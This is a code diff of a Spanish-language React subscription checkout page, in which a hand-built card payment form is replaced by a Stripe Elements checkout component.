-                    <CardIcon />
-                    <span className="text-[15px] text-[#111]">Tarjeta</span>
-                  </div>
-
-                  <div className="px-[12px] pb-[12px]">
-                    <p className="mb-[7px] text-[14px] text-[#6b7280]">Información de la tarjeta</p>
-
-                    <div id="f-card" className={`overflow-hidden rounded-[8px] border transition-colors ${
-                      field === "card"
-                        ? "vf-block-invalid border-[#e5453c] bg-[#fdf8e8]"
-                        : focus
-                          ? "border-[#4a90e2] bg-white shadow-[0_0_0_1px_#4a90e2]"
-                          : "border-[#e5e5e5] bg-white"
-                    }`}>
-                      <div className="relative flex h-[47px] items-center">
-                        <div className="min-w-0 flex-1 pr-[150px]" ref={numHostRef} />
-                        <div className="pointer-events-none absolute right-[10px] top-1/2 flex -translate-y-1/2 items-center gap-[4px]">
-                          {field === "card" ? (
-                            <AlertCircle className="h-[19px] w-[19px] text-[#e5453c]" strokeWidth={2.1} />
-                          ) : (
-                            BRAND_ICONS.map((b) => <BrandMark key={b} brand={b} />)
-                          )}
-                        </div>
-                      </div>
-
-                      <div className="grid grid-cols-2 border-t border-[#e5e5e5]">
-                        <div id="f-exp" className="flex h-[47px] items-center border-r border-[#e5e5e5]">
-                          <div className="h-full w-full min-w-0 flex-1" ref={expHostRef} />
-                        </div>
-
-                        <div id="f-cvc" className="relative flex h-[47px] items-center">
-                          <div className="h-full w-full min-w-0 flex-1" ref={cvcHostRef} />
-                          <span aria-hidden="true" className="pointer-events-none absolute right-[9px] top-1/2 -translate-y-1/2">
-                            <CvcIcon />
-                          </span>
-                        </div>
-                      </div>
-                    </div>
-
-                    <p className="mb-[7px] mt-[14px] text-[14px] text-[#111]">Nombre del titular de tarjeta</p>
-                    <div id="f-holder" className={`overflow-hidden rounded-[8px] border bg-white ${field === "holder" ? "border-[#df1b41]" : "border-[#e0e0e0] focus-within:border-[#a8a8a8]"}`}>
-                      <input id="cc-name" type="text" placeholder="Nombre completo" value={holder}
-                        onChange={(e) => { setHolder(e.target.value.toUpperCase()); clearError(); }}
-                        autoComplete="cc-name" autoCapitalize="characters" spellCheck={false} maxLength={40}
-                        aria-invalid={field === "holder"}
-                        className="h-[43px] w-full bg-white px-[11px] text-[16px] uppercase text-[#111] outline-none placeholder:normal-case placeholder:text-[#9b9b9b]" />
-                    </div>
-
-                    <p className="mb-[7px] mt-[14px] text-[14px] text-[#111]">País o región</p>
-                    <div className="relative overflow-hidden rounded-[8px] border border-[#e0e0e0] bg-white focus-within:border-[#a8a8a8]">
-                      <select id="country" value={country.code}
-                        onChange={(e) => {
-                          const c = findCountry(e.target.value) ?? FALLBACK_COUNTRY;
-                          setCountry(c);
-                          setCurrency(c.code === "HN" ? "HNL" : "USD");
-                        }}
-                        className="h-[43px] w-full cursor-pointer appearance-none bg-white pl-[12px] pr-[40px] text-[16px] text-[#111] outline-none">
-                        {COUNTRIES.map((c) => <option key={c.code} value={c.code}>{c.name}</option>)}
-                      </select>
-                      <ChevronDown className="pointer-events-none absolute right-[11px] top-1/2 h-[19px] w-[19px] -translate-y-1/2 text-[#111]" strokeWidth={2.2} />
-                    </div>
-                  </div>
-                </div>
-
-                {error && (
-                  <p role="alert"
-                    className="mt-2.5 flex items-start gap-1.5 text-[14px] leading-snug text-[#e5453c]">
-                    <AlertCircle className="mt-[1px] h-3.5 w-3.5 shrink-0" /> {error}
-                  </p>
-                )}
-
-                <button type="submit" disabled={paying}
-                  className="mt-[15px] flex h-[50px] w-full items-center justify-center gap-2 rounded-[9px] bg-[#14d96b] text-[16px] font-bold text-black transition-all duration-150 hover:bg-[#10cd63] active:scale-[0.995] disabled:opacity-70">
-                  {paying && <Loader2 className="h-[18px] w-[18px] animate-spin" />}
-                  Suscribirse
-                </button>
-
-                <p className="mt-[15px] text-center text-[13px] leading-[1.5] text-[#5c5c5c]">
-                  Si te suscribes, aceptas las{" "}
-                  <a href={LEGAL_URL} target="_blank" rel="noopener noreferrer" className="underline decoration-[#9b9b9b] underline-offset-[3px]">Condiciones</a> y las{" "}
-                  <a href={LEGAL_URL} target="_blank" rel="noopener noreferrer" className="underline decoration-[#9b9b9b] underline-offset-[3px]">Políticas de seguridad</a>.
-                  Además, autorizas el cobro por el servicio descrito en {currency} a la tasa de cambio que se muestra o que esté vigente al momento de la facturación.
-                </p>
-
-                <p className="mt-[12px] text-center text-[13px] leading-[1.5] text-[#5c5c5c]">
-                  Fluorite/Proxy proporciona este servicio conforme a sus{" "}
-                  <a href={LEGAL_URL} target="_blank" rel="noopener noreferrer" className="underline decoration-[#9b9b9b] underline-offset-[3px]">Condiciones</a> y sus{" "}
-                  <a href={LEGAL_URL} target="_blank" rel="noopener noreferrer" className="underline decoration-[#9b9b9b] underline-offset-[3px]">Políticas de seguridad</a>.
-                </p>
-
-                <div className="mt-[15px] flex justify-center">
-                  <span className="flex items-center gap-[7px] rounded-full border border-[#e0e0e0] bg-white px-[12px] py-[7px] text-[13px] text-[#111]">
-                    Vendido a través de <LinkGlyph small />
-                  </span>
-                </div>
-              </div>
-            </form>
+            <Elements stripe={stripePromise} options={elementsConfig}>
+              <Checkout
+                plan={plan}
+                amountDue={amountDue}
+                perDay={perDay}
+                currency={currency}
+                setCurrency={setCurrency}
+                annual={annual}
+                setAnnual={setAnnual}
+                save={save}
+                setSave={setSave}
+                country={country}
+                setCountry={setCountry}
+                onBack={goBack}
+                onDetails={() => setLegal("details")}
+              />
+            </Elements>
           </div>
 
           {legal && (
